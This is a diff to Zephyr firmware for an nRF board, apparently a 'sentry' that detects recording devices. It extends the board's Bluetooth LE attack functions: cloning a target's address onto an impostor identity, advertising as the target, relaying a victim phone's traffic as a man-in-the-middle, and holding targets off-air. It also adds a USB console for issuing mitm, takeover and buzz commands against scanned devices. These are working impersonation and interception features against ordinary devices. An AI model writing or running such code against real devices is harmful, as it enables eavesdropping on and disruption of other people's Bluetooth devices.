@@ -26,6 +26,7 @@
 #include <stdio.h>
 #include <zephyr/drivers/gpio.h>
 #include <zephyr/drivers/uart.h>
+#include <stdlib.h>
 #include <zephyr/sys/reboot.h>
 #include <zephyr/sys/byteorder.h>
 #include <zephyr/bluetooth/bluetooth.h>
@@ -234,13 +235,12 @@ static enum tgt_action tgt_act;
 static void cmd_target(const bt_addr_le_t *addr, enum tgt_action act);
 static void cmd_release(void);
 
-static ssize_t sentry_cmd_write(struct bt_conn *conn, const struct bt_gatt_attr *attr,
-				const void *buf, uint16_t len, uint16_t offset, uint8_t flags)
+/* Shared command dispatch: [opcode][addr_type(1)][addr(6, little-endian)].
+ * Driven by the BLE command characteristic AND by the USB console side-channel,
+ * so the board stays controllable even when its BLE control link is gone. */
+static void dispatch_cmd(const uint8_t *p, uint16_t len)
 {
-	ARG_UNUSED(conn); ARG_UNUSED(attr); ARG_UNUSED(offset); ARG_UNUSED(flags);
-	const uint8_t *p = buf;
-	if (len < 1) return len;
-	/* target commands: [opcode][addr_type(1)][addr(6, little-endian)] */
+	if (len < 1) return;
 	if (p[0] == 0x01 && len >= 8) {            /* buzz: occupy, one haptic pulse, release */
 		bt_addr_le_t t = {0}; t.type = p[1]; memcpy(t.a.val, &p[2], 6);
 		LOG_INF("command: BUZZ target");
@@ -260,6 +260,13 @@ static ssize_t sentry_cmd_write(struct bt_conn *conn, const struct bt_gatt_attr 
 		LOG_INF("command: clear detection table");
 		memset(seen, 0, sizeof(seen)); n_seen = 0;
 	}
+}
+
+static ssize_t sentry_cmd_write(struct bt_conn *conn, const struct bt_gatt_attr *attr,
+				const void *buf, uint16_t len, uint16_t offset, uint8_t flags)
+{
+	ARG_UNUSED(conn); ARG_UNUSED(attr); ARG_UNUSED(offset); ARG_UNUSED(flags);
+	dispatch_cmd(buf, len);
 	return len;
 }
 
@@ -408,6 +415,7 @@ static uint8_t adv_svc_uuid[16];
 static uint8_t impostor_id = BT_ID_DEFAULT;
 static struct bt_conn *victim_conn;         /* a victim phone on our clone (IMPOSTOR_ID) */
 static struct bt_le_ext_adv *clone_adv;
+static struct bt_le_ext_adv *ctrl_adv;      /* the control set (defined with start_sentry_adv) */
 static uint32_t relay_rx, relay_fwd, relay_drop, n_cached, fwd_writes;
 
 static void dump_local_gatt(void);
@@ -646,13 +654,28 @@ static void teardown_mirror(void)
 static void clone_addr(void)
 {
 	if (clone_adv) bt_le_ext_adv_stop(clone_adv);
+	int id;
+	if (impostor_id == BT_ID_DEFAULT) {
+		/* First clone: bt_id_reset needs the identity to already exist, and the
+		 * boot-time create is unreliable, so create the 2nd identity here
+		 * carrying the target's own address directly. Reuse id 1 if it is
+		 * already there. */
+		bt_addr_le_t ids[CONFIG_BT_ID_MAX]; size_t n = CONFIG_BT_ID_MAX;
+		bt_id_get(ids, &n);
 #if DIAG_RANDOM_CLONE
-	int e = bt_id_reset(IMPOSTOR_ID, NULL, NULL);
+		id = (n >= 2) ? bt_id_reset(IMPOSTOR_ID, NULL, NULL) : bt_id_create(NULL, NULL);
 #else
-	int e = bt_id_reset(IMPOSTOR_ID, &tgt_addr, NULL);
+		id = (n >= 2) ? bt_id_reset(IMPOSTOR_ID, &tgt_addr, NULL) : bt_id_create(&tgt_addr, NULL);
 #endif
-	if (e >= 0) { impostor_id = IMPOSTOR_ID; LOG_INF("cloned target identity onto impostor id"); }
-	else LOG_WRN("identity clone failed (%d)", e);
+	} else {
+#if DIAG_RANDOM_CLONE
+		id = bt_id_reset(impostor_id, NULL, NULL);
+#else
+		id = bt_id_reset(impostor_id, &tgt_addr, NULL);
+#endif
+	}
+	if (id >= 0) { impostor_id = id; LOG_WRN("cloned target identity onto impostor id %d", id); }
+	else LOG_WRN("identity clone failed (%d); clone will advertise on own address", id);
 }
 static void start_clone_adv(void)
 {
@@ -663,20 +686,29 @@ static void start_clone_adv(void)
 		.data_len = strlen(target_name), .data = (const uint8_t *)target_name };
 	if (adv_svc_uuid[0] || adv_svc_uuid[1]) ad[n++] = (struct bt_data){
 		.type = BT_DATA_UUID128_ALL, .data_len = 16, .data = adv_svc_uuid };
-	if (!clone_adv) {
-		struct bt_le_adv_param p = BT_LE_ADV_PARAM_INIT(
-			BT_LE_ADV_OPT_CONNECTABLE | BT_LE_ADV_OPT_USE_IDENTITY,
-			BT_GAP_ADV_FAST_INT_MIN_2, BT_GAP_ADV_FAST_INT_MAX_2, NULL);
-		p.id = impostor_id;
-		int e = bt_le_ext_adv_create(&p, NULL, &clone_adv);
-		if (e) { LOG_ERR("clone ext-adv create failed (%d)", e); return; }
-	}
+	/* The nRF SoftDevice Controller will not hold a second connectable ext-adv
+	 * set context alongside the control set while two links are up (start fails
+	 * -ENOMEM), so keep exactly ONE adv-set object alive: delete the control set
+	 * and (re)create the clone in its place. Deleting an advert never drops a
+	 * live connection, so a control GATT link opened earlier stays up; fresh
+	 * control access returns on release, or via the USB side-channel. */
+	if (ctrl_adv) { bt_le_ext_adv_stop(ctrl_adv); bt_le_ext_adv_delete(ctrl_adv); ctrl_adv = NULL; }
+	if (clone_adv) { bt_le_ext_adv_stop(clone_adv); bt_le_ext_adv_delete(clone_adv); clone_adv = NULL; }
+	struct bt_le_adv_param p = BT_LE_ADV_PARAM_INIT(
+		BT_LE_ADV_OPT_CONNECTABLE | BT_LE_ADV_OPT_USE_IDENTITY,
+		BT_GAP_ADV_FAST_INT_MIN_2, BT_GAP_ADV_FAST_INT_MAX_2, NULL);
+	p.id = impostor_id;
+	int e = bt_le_ext_adv_create(&p, NULL, &clone_adv);
+	if (e) { LOG_ERR("clone ext-adv create failed (%d)", e); return; }
 	if (bt_le_ext_adv_set_data(clone_adv, ad, n, NULL, 0)) { LOG_WRN("clone set_data failed"); return; }
-	int e = bt_le_ext_adv_start(clone_adv, BT_LE_EXT_ADV_START_DEFAULT);
+	e = bt_le_ext_adv_start(clone_adv, BT_LE_EXT_ADV_START_DEFAULT);
 	if (e && e != -EALREADY) LOG_ERR("clone adv start failed (%d)", e);
-	else LOG_WRN("advertising CLONE '%s' as a 2nd set (control stays up)", target_name);
+	else LOG_WRN("advertising CLONE '%s' (impersonating the target; control advert paused)", target_name);
 }
-static void stop_clone_adv(void) { if (clone_adv) bt_le_ext_adv_stop(clone_adv); }
+static void stop_clone_adv(void)
+{
+	if (clone_adv) { bt_le_ext_adv_stop(clone_adv); bt_le_ext_adv_delete(clone_adv); clone_adv = NULL; }
+}
 
 static void mirror_work_handler(struct k_work *work)
 {
@@ -802,6 +834,8 @@ static void disconnected(struct bt_conn *conn, uint8_t reason)
 		if (victim_conn) { bt_conn_disconnect(victim_conn, BT_HCI_ERR_REMOTE_USER_TERM_CONN); }
 		led_set(false, phone_conn ? false : true, phone_conn ? true : false);
 		bt_le_scan_start(BT_LE_SCAN_ACTIVE, scan_cb);
+		/* bring the control advert back now the clone has freed the connectable slot */
+		k_work_schedule(&adv_restart_work, K_MSEC(300));
 		sentry_notify_status();
 	} else if (conn == victim_conn) {
 		LOG_INF("victim left the clone (%u)", reason);
@@ -811,8 +845,11 @@ static void disconnected(struct bt_conn *conn, uint8_t reason)
 		LOG_INF("phone/browser disconnected (%u)", reason);
 		bt_conn_unref(phone_conn); phone_conn = NULL;
 		det_subscribed = false; sta_subscribed = false;
-		/* re-advertise off the callback context (inline returns -EACCES) */
-		k_work_schedule(&adv_restart_work, K_MSEC(200));
+		/* re-advertise off the callback context (inline returns -EACCES), but NOT
+		 * while a MITM clone owns the single connectable slot; control comes back
+		 * when the target is released. */
+		if (tgt_act != ACT_MITM)
+			k_work_schedule(&adv_restart_work, K_MSEC(200));
 	}
 }
 BT_CONN_CB_DEFINE(conn_cbs) = { .connected = connected, .disconnected = disconnected };
@@ -831,7 +868,6 @@ static const struct bt_data sentry_sd[] = {
  * compatibility). Being a dedicated set means it can run alongside the clone's
  * advert (stage 2, a 2nd set on identity 1), so the control board stays
  * discoverable even while it is impersonating a target. */
-static struct bt_le_ext_adv *ctrl_adv;
 static int start_sentry_adv(void)
 {
 	int err;
@@ -861,6 +897,83 @@ static void adv_restart_work_handler(struct k_work *work)
 		k_work_schedule(&adv_restart_work, K_MSEC(300));
 }
 
+/* USB console side-channel: guaranteed out-of-band control over the same CDC
+ * console, independent of any BLE link. Lets you drive the board (and, crucially,
+ * RELEASE a MITM) even if the BLE control connection is gone. Line-based:
+ *   l / list            list detected devices with an index
+ *   s / state           current mode + target
+ *   m N / mitm N        full MITM on device index N
+ *   t N / takeover N    hold device index N off-air
+ *   b N / buzz N        buzz device index N
+ *   r / release         release the held target
+ *   c / clear           clear the detection table
+ */
+static void usb_target(int idx, uint8_t op)
+{
+	if (idx < 0 || idx >= MAX_SEEN || !seen[idx].used) { printk("usb: no device at index %d\n", idx); return; }
+	uint8_t cmd[8]; cmd[0] = op; cmd[1] = seen[idx].addr.type;
+	memcpy(&cmd[2], seen[idx].addr.a.val, 6);
+	char s[BT_ADDR_LE_STR_LEN]; bt_addr_le_to_str(&seen[idx].addr, s, sizeof(s));
+	printk("usb: cmd 0x%02x -> [%d] %s %s\n", op, idx, seen[idx].device, s);
+	dispatch_cmd(cmd, 8);
+}
+static void usb_list(void)
+{
+	int shown = 0;
+	for (int i = 0; i < MAX_SEEN; i++) {
+		if (!seen[i].used) continue;
+		char s[BT_ADDR_LE_STR_LEN]; bt_addr_le_to_str(&seen[i].addr, s, sizeof(s));
+		printk("  [%d] %-28s %s  rssi=%d  %s\n", i, seen[i].device, s, seen[i].rssi, scope_str(seen[i].scope));
+		shown++;
+	}
+	if (!shown) printk("  (no devices seen yet)\n");
+}
+static void usb_state(void)
+{
+	const char *mode = !tgt_conn ? "scan" : tgt_act == ACT_BUZZ ? "buzz" :
+			   tgt_act == ACT_MITM ? "mitm" : "held";
+	char s[BT_ADDR_LE_STR_LEN] = "-";
+	if (tgt_conn) bt_addr_le_to_str(&tgt_addr, s, sizeof(s));
+	printk("usb: mode=%s target=%s mirror=%d relay_rx=%u fwd=%u\n", mode, s, mirror_built, relay_rx, relay_fwd);
+}
+static void usb_cmd_line(char *ln)
+{
+	while (*ln == ' ') ln++;
+	if (!*ln) return;
+	char c = ln[0];
+	int idx = -1;
+	for (char *q = ln; *q; q++) if (*q >= '0' && *q <= '9') { idx = atoi(q); break; }
+	if (c == 'r') { dispatch_cmd((uint8_t[]){0x04}, 1); printk("usb: release\n"); }
+	else if (c == 'c') { dispatch_cmd((uint8_t[]){0x02}, 1); printk("usb: cleared\n"); }
+	else if (c == 's') usb_state();
+	else if (c == 'l') usb_list();
+	else if (c == 'm') usb_target(idx, 0x05);
+	else if (c == 't') usb_target(idx, 0x03);
+	else if (c == 'b') usb_target(idx, 0x01);
+	else if (c == 'h' || c == '?')
+		printk("usb cmds: l=list s=state m N=mitm t N=takeover b N=buzz r=release c=clear\n");
+	else printk("usb: '%c'? try h for help\n", c);
+}
+static void usb_cmd_thread(void)
+{
+	const struct device *cdc = DEVICE_DT_GET(DT_CHOSEN(zephyr_console));
+	if (!device_is_ready(cdc)) return;
+	static char ln[48]; int li = 0;
+	unsigned char ch;
+	while (1) {
+		if (uart_poll_in(cdc, &ch) == 0) {
+			if (ch == '\r' || ch == '\n') {
+				if (li) { ln[li] = '\0'; usb_cmd_line(ln); li = 0; }
+			} else if (li < (int)sizeof(ln) - 1) {
+				ln[li++] = ch;
+			}
+		} else {
+			k_sleep(K_MSEC(25));
+		}
+	}
+}
+K_THREAD_DEFINE(usbcmd_tid, 1024, usb_cmd_thread, NULL, NULL, NULL, 7, 0, 0);
+
 /* hands-free reflash: 1200bps touch */
 #define ADAFRUIT_UF2_MAGIC 0x57
 static void bootloader_touch_thread(void)
@@ -887,11 +1000,7 @@ int main(void)
 	int err = bt_enable(NULL);
 	if (err) { LOG_ERR("bt_enable failed (%d)", err); return 0; }
 	LOG_INF("bugged-out-sentry up: %d known recording-device signatures loaded", N_SIGS);
-
-	/* ensure a 2nd identity exists for the MITM clone (IMPOSTOR_ID) */
-	bt_addr_le_t ids[CONFIG_BT_ID_MAX]; size_t id_count = CONFIG_BT_ID_MAX;
-	bt_id_get(ids, &id_count);
-	if (id_count < 2) bt_id_create(NULL, NULL);
+	/* The MITM clone creates its 2nd identity on demand in clone_addr(). */
 
 	start_sentry_adv();
 	err = bt_le_scan_start(BT_LE_SCAN_ACTIVE, scan_cb);
